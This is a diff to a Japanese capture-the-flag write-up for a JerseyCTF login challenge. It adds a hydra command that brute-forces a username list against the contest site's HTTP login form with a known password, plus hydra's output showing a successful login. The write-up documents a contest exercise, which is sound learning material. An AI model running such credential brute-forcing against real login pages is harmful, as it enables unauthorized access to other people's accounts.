@@ -34,7 +34,18 @@ username=aaaa&password=bbbb&submit=Login
 ```
 
 問題文からパスワードはlightswitchon_and_offLOL26なので、
-リストを元にBluteforceしていけばいい。
+リストを元に #hydra でBluteforceしていけばいい。
 
+```bash
+$ echo lightswitchon_and_offLOL26 > pass.txt
+
+$ hydra -L users.txt -P pass.txt www.jerseyctf.online http-post-form "/:username=^USER^&password=^PASS^&submit=Login:Invalid login" 
+Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2022-04-09 19:30:56
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 500 login tries (l:500/p:1), ~32 tries per task
+[DATA] attacking http-post-form://www.jerseyctf.online:80/:username=^USER^&password=^PASS^&submit=Login:Invalid login
+[80][http-post-form] host: www.jerseyctf.online   login: xxxxxxxx   password: lightswitchon_and_offLOL26
+```
 
 
